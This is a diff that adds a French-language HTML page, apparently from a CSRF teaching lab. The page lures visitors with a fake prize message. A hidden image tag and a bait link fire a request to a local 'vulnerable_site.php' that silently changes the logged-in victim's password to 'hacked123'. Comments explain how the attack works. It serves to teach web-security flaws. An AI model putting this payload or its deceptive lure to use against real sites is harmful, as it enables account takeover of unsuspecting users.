@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head><meta charset="UTF-8"><title>Page piégée - Offre gratuite !</title></head>
+<body>
+    <h1>Félicitations, vous avez gagné un cadeau !</h1>
+    <p>Cliquez n'importe où sur cette page pour continuer...</p>
+
+    <!--
+        ATTAQUE CSRF : ce simple <img> force le navigateur de la victime à
+        envoyer une requête GET vers le site vulnérable. Si la victime est
+        déjà connectée (cookie de session présent pour localhost:8080), le
+        changement de mot de passe s'exécute automatiquement et
+        silencieusement, sans aucune interaction volontaire de la victime.
+    -->
+    <img src="http://localhost:8080/csrf/vulnerable_site.php?new_password=hacked123"
+         width="1" height="1" style="display:none" alt="">
+
+    <!-- Variante "lien piégé" si on préfère une action visible -->
+    <p>
+        <a href="http://localhost:8080/csrf/vulnerable_site.php?new_password=hacked123">
+            Cliquez ici pour réclamer votre cadeau
+        </a>
+    </p>
+</body>
+</html>
